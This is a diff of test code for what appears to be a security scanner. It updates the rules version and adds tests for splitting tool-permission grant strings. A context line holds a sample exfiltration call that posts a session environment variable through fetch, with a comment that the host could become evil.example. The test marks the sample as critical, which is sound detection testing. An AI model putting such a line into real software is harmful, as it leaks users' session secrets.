@@ -38,7 +38,7 @@ describe('rule table', () => {
   });
 
   it('has the rules version and no stateful (global or sticky) regexes', () => {
-    expect(RULES_VERSION).toBe('2');
+    expect(RULES_VERSION).toBe('3');
     for (const r of RULES) expect(r.re.flags).not.toMatch(/[gy]/);
   });
 
@@ -325,5 +325,17 @@ describe('downgrade contexts', () => {
     ]) expect(one(file('a.sh', t), r).severity, t).toBe('critical');
     // P2-R12 5 (round 4): an interpolated template is not a loopback literal (`${port}` can be `1@evil.example`).
     expect(one(file('a.js', 'fetch(`http://127.0.0.1:${port}/s`, { body: process.env.SESSION })\n'), r).severity).toBe('critical');
+  });
+});
+
+describe('toolGrants splitting', () => {
+  it('splits a space-separated string outside parentheses, lowercase names included', async () => {
+    const { toolGrants } = await import('../../src/scan/rules.js');
+    expect(toolGrants('Bash(git commit:*) mcp__x__y Read')).toEqual(['Bash(git commit:*)', 'mcp__x__y', 'Read']);
+    expect(toolGrants('Read, Grep,Bash(git:*)')).toEqual(['Read', 'Grep', 'Bash(git:*)']);
+    expect(toolGrants(['Read', 'Bash(git:*)'])).toEqual(['Read', 'Bash(git:*)']);
+    // An unclosed parenthesis must not hide a grant: fall back to splitting on all whitespace.
+    expect(toolGrants('WebFetch( Bash')).toEqual(['WebFetch(', 'Bash']);
+    expect(toolGrants('Read(x Bash Write')).toEqual(['Read(x', 'Bash', 'Write']);
   });
 });
